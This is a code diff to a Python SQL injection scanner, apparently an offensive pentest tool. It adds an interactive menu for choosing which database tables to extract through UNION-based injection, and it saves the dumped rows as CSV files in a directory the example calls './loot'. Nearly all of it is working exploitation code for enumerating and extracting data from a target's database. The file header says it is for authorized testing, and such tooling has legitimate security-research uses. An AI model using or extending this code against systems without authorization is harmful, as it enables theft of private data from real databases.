@@ -5,6 +5,7 @@ For authorized penetration testing, CTF challenges, and security research only.
 """
 
 import argparse
+import csv
 import sys
 import os
 import time
@@ -760,13 +761,10 @@ def _dump_rows_query(dbms, table, columns, limit):
             f"FROM (SELECT * FROM `{table}` LIMIT {limit}) sqlx_sub)")  # MySQL / Generic
 
 
-def union_dump_database(session, method, url, param, base_params, base_data,
-                        col_count, string_col, dbms, timeout, delay,
-                        max_tables=5, max_columns=20, max_rows=10):
-    """Auto-dump table/column names and row data, reusing the already-proven
-    UNION string-column + marker extraction from union_extract_data."""
-    dbms_key = dbms if dbms in ("MySQL", "PostgreSQL", "MSSQL", "SQLite") else "Generic"
-
+def _union_query_runner(session, method, url, param, base_params, base_data,
+                        col_count, string_col, dbms_key, timeout, delay):
+    """Returns a function(inner_expr) -> extracted string, via the proven
+    UNION string-column + marker extraction technique."""
     def run_query(inner_expr):
         marker = "SQLX" + "".join(random.choices(string.ascii_uppercase, k=5))
         wrapped = _dump_wrap_marker(dbms_key, inner_expr, marker)
@@ -786,20 +784,25 @@ def union_dump_database(session, method, url, param, base_params, base_data,
                     return m.group(1)
             sleep_jitter(delay)
         return None
+    return run_query
 
-    dump = {}
 
-    log_info("  Auto-dumping database contents (UNION)...")
+def union_list_tables(session, method, url, param, base_params, base_data,
+                      col_count, string_col, dbms, timeout, delay, max_tables=200):
+    """Enumerate table names only (no column/row extraction yet)."""
+    dbms_key = dbms if dbms in ("MySQL", "PostgreSQL", "MSSQL", "SQLite") else "Generic"
+    run_query = _union_query_runner(session, method, url, param, base_params, base_data,
+                                    col_count, string_col, dbms_key, timeout, delay)
     raw_tables = run_query(_dump_tables_query(dbms_key))
     if not raw_tables:
-        log_warn("  Could not enumerate tables")
-        return dump
+        return dbms_key, run_query, []
     tables = [t for t in raw_tables.split(DUMP_ROWSEP) if t and _safe_ident(t)][:max_tables]
-    if not tables:
-        log_warn("  No usable table names returned")
-        return dump
-    log_ok(f"  Found {len(tables)} table(s): {', '.join(tables)}")
+    return dbms_key, run_query, tables
 
+
+def union_dump_tables(run_query, dbms_key, tables, max_columns=20, max_rows=10):
+    """Dump columns + sample rows for exactly the given tables."""
+    dump = {}
     for table in tables:
         raw_cols = run_query(_dump_columns_query(dbms_key, table))
         if not raw_cols:
@@ -815,6 +818,87 @@ def union_dump_database(session, method, url, param, base_params, base_data,
             rows = [r.split(DUMP_COLSEP) for r in raw_rows.split(DUMP_ROWSEP)]
             log_ok(f"  [{table}] dumped {len(rows)} row(s)")
         dump[table] = {"columns": columns, "rows": rows}
+    return dump
+
+
+def prompt_table_selection(tables):
+    """Interactive menu: pick which enumerated tables to dump. Returns the
+    chosen subset, in the order the user typed them (deduplicated)."""
+    print(f"\n{BLU}[Tables trouvées]{RESET}")
+    for i, t in enumerate(tables, 1):
+        print(f"  {CYN}{i}{RESET}. {t}")
+    print(f"\n{YLW}[?]{RESET} Quelles tables extraire ? Numéros séparés par des virgules "
+          f"(ex: 1,3), {BOLD}all{RESET} pour tout, ou vide pour annuler.")
+    try:
+        line = input("  > ").strip().lower()
+    except (EOFError, KeyboardInterrupt):
+        return []
+    if not line:
+        return []
+    if line == "all":
+        return list(tables)
+    chosen, seen = [], set()
+    for part in line.split(","):
+        part = part.strip()
+        if not part.isdigit():
+            continue
+        i = int(part)
+        if 1 <= i <= len(tables) and tables[i - 1] not in seen:
+            seen.add(tables[i - 1])
+            chosen.append(tables[i - 1])
+    return chosen
+
+
+def save_dump_to_dir(dump, dump_dir, target_label):
+    """Write one CSV file per dumped table under dump_dir. Returns the list
+    of file paths written."""
+    os.makedirs(dump_dir, exist_ok=True)
+    safe_label = re.sub(r"[^A-Za-z0-9_.-]", "_", target_label)[:60]
+    written = []
+    for table, info in dump.items():
+        path = os.path.join(dump_dir, f"{safe_label}__{table}.csv")
+        with open(path, "w", newline="", encoding="utf-8") as fh:
+            w = csv.writer(fh)
+            w.writerow(info["columns"])
+            w.writerows(info["rows"])
+        written.append(path)
+    return written
+
+
+def union_dump_database(session, method, url, param, base_params, base_data,
+                        col_count, string_col, dbms, timeout, delay,
+                        max_tables=5, max_columns=20, max_rows=10,
+                        interactive=False, dump_dir=None):
+    """Auto-dump table/column names and row data, reusing the already-proven
+    UNION string-column + marker extraction from union_extract_data. In
+    interactive mode, lists every table found and lets the user choose which
+    ones to extract instead of dumping the first `max_tables` automatically."""
+    log_info("  Auto-dumping database contents (UNION)...")
+    list_cap = 200 if interactive else max_tables
+    dbms_key, run_query, tables = union_list_tables(
+        session, method, url, param, base_params, base_data,
+        col_count, string_col, dbms, timeout, delay, max_tables=list_cap,
+    )
+    if not tables:
+        log_warn("  Could not enumerate tables")
+        return {}
+    log_ok(f"  Found {len(tables)} table(s): {', '.join(tables)}")
+
+    if interactive:
+        tables = prompt_table_selection(tables)
+        if not tables:
+            log_warn("  Aucune table sélectionnée — dump annulé.")
+            return {}
+    else:
+        tables = tables[:max_tables]
+
+    dump = union_dump_tables(run_query, dbms_key, tables, max_columns, max_rows)
+
+    if dump and dump_dir:
+        label = f"{urlparse(url).netloc or 'target'}_{param}"
+        paths = save_dump_to_dir(dump, dump_dir, label)
+        for p in paths:
+            log_ok(f"  Téléchargé -> {p}")
 
     return dump
 
@@ -925,7 +1009,8 @@ def check_time_based(session, method, url, param, base_params, base_data,
 
 def detect_union_columns(session, method, url, param, base_params, base_data,
                          timeout, delay, max_cols=20, dbms=None, dump=False,
-                         max_tables=5, max_columns=20, max_rows=10):
+                         max_tables=5, max_columns=20, max_rows=10,
+                         interactive=False, dump_dir=None):
     """ORDER BY technique to find column count, then extract DB data via UNION SELECT."""
     for n in range(1, max_cols + 1):
         for template in UNION_ORDER_BY:
@@ -958,6 +1043,7 @@ def detect_union_columns(session, method, url, param, base_params, base_data,
                         session, method, url, param, base_params, base_data,
                         col_count, string_col, dbms, timeout, delay,
                         max_tables=max_tables, max_columns=max_columns, max_rows=max_rows,
+                        interactive=interactive, dump_dir=dump_dir,
                     )
                 return col_count, payload, db_dump
         sleep_jitter(delay)
@@ -1085,8 +1171,9 @@ class SQLScanner:
                 cols, p, db_dump = detect_union_columns(
                     self.session, method, url, param,
                     base_params, base_data, self.args.timeout, self.args.delay,
-                    dbms=found_dbms, dump=self.args.dump,
+                    dbms=found_dbms, dump=self.args.dump or self.args.dump_select,
                     max_tables=self.args.dump_tables, max_rows=self.args.dump_rows,
+                    interactive=self.args.dump_select, dump_dir=self.args.dump_dir,
                 )
                 if cols:
                     log_ok(f"UNION column count for [{param}]: {cols} (via {p})")
@@ -1267,6 +1354,9 @@ Examples:
 
   # Crawl forms on one page + route through Burp
   python sqlscan.py -u "http://target.local/page?id=1" --crawl-forms --proxy http://127.0.0.1:8080
+
+  # List every table found, pick which ones to extract, save each as a CSV
+  python sqlscan.py -u "http://target.local/page?id=1" --dump-select --dump-dir ./loot
         """,
     )
     p.add_argument("-u", "--url",          required=True, help="Target URL (start point)")
@@ -1305,12 +1395,24 @@ Examples:
              "(implies -t U and -l 3 if not already set)",
     )
     dump_grp.add_argument(
+        "--dump-select", action="store_true",
+        help="Like --dump, but lists every table found first and lets you pick which ones "
+             "to extract (comma-separated numbers or 'all') instead of taking the first "
+             "--dump-tables automatically (implies -t U and -l 3 if not already set)",
+    )
+    dump_grp.add_argument(
         "--dump-tables", type=int, default=5, metavar="N",
-        help="Max number of tables to dump (default 5)",
+        help="Max number of tables to dump in non-interactive --dump mode (default 5; "
+             "--dump-select lists them all and lets you choose instead)",
     )
     dump_grp.add_argument(
         "--dump-rows", type=int, default=10, metavar="N",
         help="Max rows per table to dump (default 10)",
+    )
+    dump_grp.add_argument(
+        "--dump-dir", metavar="DIR",
+        help="Save each dumped table as a CSV file under DIR (works with --dump or "
+             "--dump-select) instead of only printing it to the terminal",
     )
 
     p.add_argument("--proxy",              help="HTTP proxy (e.g. http://127.0.0.1:8080)")
@@ -1353,7 +1455,7 @@ def main():
         args.technique = "EBTUSH"
         args.level = 3
 
-    if args.dump:
+    if args.dump or args.dump_select:
         if "U" not in args.technique.upper():
             args.technique += "U"
         if args.level < 3:
